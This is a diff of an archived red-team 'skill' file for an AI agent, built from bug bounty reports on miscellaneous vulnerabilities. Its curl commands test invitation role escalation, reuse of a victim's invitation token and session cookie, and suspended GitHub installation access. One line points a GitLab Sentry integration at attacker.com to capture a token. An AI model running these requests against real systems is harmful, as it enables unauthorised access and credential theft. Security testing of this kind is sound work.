@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/hunt-misc/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/hunt-misc/SKILL.md on 2026-10-21 -->
+
 ---
 name: hunt-misc
 description: Hunting skill for misc vulnerabilities. Built from 225 public bug bounty reports. Use when hunting misc on any target.
@@ -9,6 +11,9 @@ license: MIT
 category: redteam
 tags: [misc, hunt, redteam]
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/hunt-misc`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-misc/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/hunt-misc`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/hunt-misc/…')`，不要相对 `references/legacy/` 解析。
 
@@ -129,7 +134,7 @@ curl --max-time 30 --connect-timeout 10 -X POST "https://target.com/invitations/
   -d '{"role":"admin"}'
 
 # Test invitation token for another user
-curl --max-time 30 --connect-timeout 10 -X GET "https://target.com/partners/PARTNER_ID/invitation/accept?token=<REDACTED>" \
+curl --max-time 30 --connect-timeout 10 -X GET "https://target.com/partners/PARTNER_ID/invitation/accept?token=LEAKED_TOKEN" \
   -H "Cookie: session=VICTIM_SESSION"
 ```
 
@@ -140,7 +145,7 @@ curl --max-time 30 --connect-timeout 10 -H "Authorization: token ghp_MINIMAL_SCO
   "https://api.github.com/repos/org/private-repo/issues"
 
 # Test suspended installation access
-curl --max-time 30 --connect-timeout 10 -H "Authorization: Bearer <BEARER-REDACTED>" \
+curl --max-time 30 --connect-timeout 10 -H "Authorization: Bearer USER_TO_SERVER_TOKEN" \
   "https://api.github.com/app/installations/SUSPENDED_INSTALL_ID"
 ```
 
@@ -148,7 +153,7 @@ curl --max-time 30 --connect-timeout 10 -H "Authorization: Bearer <BEARER-REDACT
 ```bash
 # Change Sentry URL to internal listener
 curl --max-time 30 --connect-timeout 10 -X PUT "https://gitlab.com/api/v4/projects/PROJECT_ID/services/sentry" \
-  -H "PRIVATE-TOKEN: <REDACTED>" \
+  -H "PRIVATE-TOKEN: MAINTAINER_TOKEN" \
   -d '{"api_url": "https://attacker.com/capture", "auth_token": "sentry_token"}'
 ```
 
